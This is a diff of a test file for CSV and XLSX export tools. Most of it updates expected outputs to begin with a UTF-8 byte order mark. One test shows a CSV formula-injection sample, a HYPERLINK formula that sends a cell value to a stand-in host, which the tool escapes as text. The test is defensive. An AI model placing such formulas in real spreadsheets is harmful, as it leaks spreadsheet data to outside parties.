@@ -748,7 +748,7 @@ describe('document_xlsx and document_csv', () => {
       { filename: 'safe-ids', rows: [[9007199254740991]] },
       { session },
     )
-    expect(readFileSync(pathOf(csv), 'utf8')).toBe('9007199254740991\r\n')
+    expect(readFileSync(pathOf(csv), 'utf8')).toBe('\uFEFF9007199254740991\r\n')
   })
 
   it('does not write a blank CSV line for an empty header list', async () => {
@@ -757,7 +757,18 @@ describe('document_xlsx and document_csv', () => {
       { header: [], rows: [['a', 1]] },
       { session },
     )
-    expect(readFileSync(pathOf(result), 'utf8')).toBe('a,1\r\n')
+    expect(readFileSync(pathOf(result), 'utf8')).toBe('\uFEFFa,1\r\n')
+  })
+
+  it('marks CSV files as UTF-8 so accents open right in Excel', async () => {
+    const result = await executeTool(
+      document_csv,
+      { rows: [['\u00e9']], filename: 'bom' },
+      { session },
+    )
+    const bytes = readFileSync(pathOf(result))
+    expect([...bytes.subarray(0, 3)]).toEqual([0xef, 0xbb, 0xbf])
+    expect(bytes.subarray(3).toString('utf8')).toBe('\u00e9\r\n')
   })
 
   it('writes RFC 4180 CSV', async () => {
@@ -766,7 +777,9 @@ describe('document_xlsx and document_csv', () => {
       { header: ['a', 'b'], rows: [['x,y', 2]], filename: 'out' },
       { session },
     )
-    expect(readFileSync(pathOf(result), 'utf8')).toBe('a,b\r\n"x,y",2\r\n')
+    expect(readFileSync(pathOf(result), 'utf8')).toBe(
+      '\uFEFFa,b\r\n"x,y",2\r\n',
+    )
   })
 
   it('writes a CSV without a blank first row when the header list is empty', async () => {
@@ -782,7 +795,7 @@ describe('document_xlsx and document_csv', () => {
       },
       { session },
     )
-    expect(readFileSync(pathOf(result), 'utf8')).toBe('a,1\r\nb,2\r\n')
+    expect(readFileSync(pathOf(result), 'utf8')).toBe('\uFEFFa,1\r\nb,2\r\n')
   })
 
   it('writes copied formulas into a CSV as text and leaves other cells alone', async () => {
@@ -800,7 +813,7 @@ describe('document_xlsx and document_csv', () => {
     )
     expect(readFileSync(pathOf(result), 'utf8')).toBe(
       [
-        "'=1+1,b,c,d,e",
+        "\uFEFF'=1+1,b,c,d,e",
         `"'=HYPERLINK(""http://x.test/?""&A1,""Open"")",'@SUM(A1),`,
         '"-$1,200.00",+1 (555) 010-1234,@ada_l,-4.5,-',
         '',
